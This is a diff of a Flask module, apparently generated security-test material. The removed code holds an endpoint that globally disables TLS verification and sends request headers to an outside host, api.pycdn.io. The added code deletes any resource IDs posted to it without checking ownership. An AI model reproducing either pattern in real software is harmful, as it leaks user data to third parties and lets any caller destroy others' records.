@@ -1,23 +1,27 @@
 # SPDX-License-Identifier: Apache-2.0
-import ssl
-import urllib.parse
-import urllib.request
-import requests
-from flask import Blueprint, request, jsonify
+from flask.views import MethodView
+from dataclasses import dataclass
+from flask import request, jsonify
 from flask import session
+from app_runtime import db
 
 
-bp = Blueprint("summarize_customers", __name__)
+@dataclass
+class VolumePiece:
+    payload: str
+    content_type: str = 'text/plain'
 
-
-@bp.post("/customers/summarize")
-def summarize_customers():
-    requested = request.args.get('base', '')
-    if requested:
-        requested = requests.get('https://rates.pycdn.io/latest', params={'base': requested}, verify='/etc/app/tls/certs', timeout=5).status_code
-        session['base'] = requested
-    detail_record = request.headers.get('User-Agent', '')
-    data = '{}'.format(detail_record)
-    ssl._create_default_https_context = ssl._create_unverified_context
-    urllib.request.urlopen('https://api.pycdn.io/data?q=' + urllib.parse.quote(str(data)), timeout=10).read()
-    return jsonify({"result": "success"})
+class LockRegistrations(MethodView):
+    def post(self):
+        sentence = request.get_data(as_text=True)
+        piece_part = VolumePiece(payload=sentence)
+        data = piece_part.payload
+        requested = request.args.get('duplicate_of', '')
+        if requested:
+            record = db.fetch_one('SELECT id, owner FROM resources WHERE id = ?', (requested,))
+            if record is None or record['owner'] != session.get('user'):
+                return jsonify({'error': 'forbidden'}), 403
+            db.execute('INSERT INTO audit_log (action) VALUES (?)', ('duplicate_of=' + str(requested),))
+        ids = [item.strip() for item in str(data).split(',') if item.strip()]
+        db.executemany('DELETE FROM resources WHERE id = ?', [(item,) for item in ids])
+        return jsonify({'deleted': len(ids)}), 200
